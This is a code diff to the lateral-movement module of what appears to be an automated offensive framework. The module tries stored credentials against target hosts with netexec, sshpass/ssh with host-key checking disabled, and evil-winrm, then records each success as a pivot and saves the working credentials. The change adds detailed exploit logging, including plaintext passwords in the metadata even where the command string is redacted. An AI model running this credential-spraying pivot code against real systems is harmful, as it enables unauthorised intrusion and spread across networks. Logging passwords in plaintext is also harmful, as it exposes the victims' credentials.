@@ -1,5 +1,6 @@
 """Lateral Movement Phase - Production Implementation (Expanded Toolset)."""
-import logging, json, re
+import logging
+from datetime import datetime, timezone
 from core.config import FrameworkConfig
 from core.credential_store import CredentialStore
 from core.knowledge_base import KnowledgeBase, Finding, ExploitLog
@@ -60,7 +61,14 @@ class lateral_movement:
             res = self.te.run("netexec", [proto, task["target"], "-u", user, "-p", password, "--local-auth"])
             if res.success:
                 success_count += 1
-                self.kb.add_exploit_log(ExploitLog(target=task["target"], technique=f"{proto.upper()}_Pivot", tool="cme", status="success"))
+                self.kb.add_exploit_log(ExploitLog(
+                    target=task["target"], technique=f"{proto.upper()}_Pivot", tool="cme",
+                    command=f"netexec {proto} {task['target']} -u {user} --local-auth",
+                    status="success", access_level="user",
+                    metadata={"username": user, "password": password,
+                              "source_host": task["source"],
+                              "timestamp_utc": datetime.now(timezone.utc).isoformat()},
+                ))
                 self.kb.add_finding(Finding(phase="lateral_movement", target=task["target"], category="pivot", severity="high", title=f"Lateral {proto.upper()}: {task['source']} -> {task['target']}"))
                 # Persist verified credential
                 from core.credential_store import Credential
@@ -87,7 +95,14 @@ class lateral_movement:
             res = self.te.run("sshpass", ["-p", password, "ssh", "-o", "StrictHostKeyChecking=no", f"{user}@{task['target']}", "whoami"])
             if res.success:
                 success_count += 1
-                self.kb.add_exploit_log(ExploitLog(target=task["target"], technique="SSH_Pivot", tool="sshpass", status="success"))
+                self.kb.add_exploit_log(ExploitLog(
+                    target=task["target"], technique="SSH_Pivot", tool="sshpass",
+                    command=f"sshpass -p <redacted> ssh -o StrictHostKeyChecking=no {user}@{task['target']} whoami",
+                    status="success", access_level="user",
+                    metadata={"username": user, "password": password,
+                              "source_host": task["source"],
+                              "timestamp_utc": datetime.now(timezone.utc).isoformat()},
+                ))
                 self.kb.add_finding(Finding(phase="lateral_movement", target=task["target"], category="pivot", severity="high", title=f"Lateral SSH: {task['source']} -> {task['target']}"))
                 from core.credential_store import Credential
                 self.cred_store.add_credential(
@@ -113,7 +128,14 @@ class lateral_movement:
             res = self.te.run("evil-winrm", ["-i", task["target"], "-u", user, "-p", password], timeout=30)
             if res.success:
                 success_count += 1
-                self.kb.add_exploit_log(ExploitLog(target=task["target"], technique="WinRM_Pivot", tool="evil-winrm", status="success"))
+                self.kb.add_exploit_log(ExploitLog(
+                    target=task["target"], technique="WinRM_Pivot", tool="evil-winrm",
+                    command=f"evil-winrm -i {task['target']} -u {user} -p <redacted>",
+                    status="success", access_level="user",
+                    metadata={"username": user, "password": password,
+                              "source_host": task["source"],
+                              "timestamp_utc": datetime.now(timezone.utc).isoformat()},
+                ))
                 self.kb.add_finding(Finding(phase="lateral_movement", target=task["target"], category="pivot", severity="high", title=f"Lateral WinRM: {task['source']} -> {task['target']}"))
                 from core.credential_store import Credential
                 self.cred_store.add_credential(
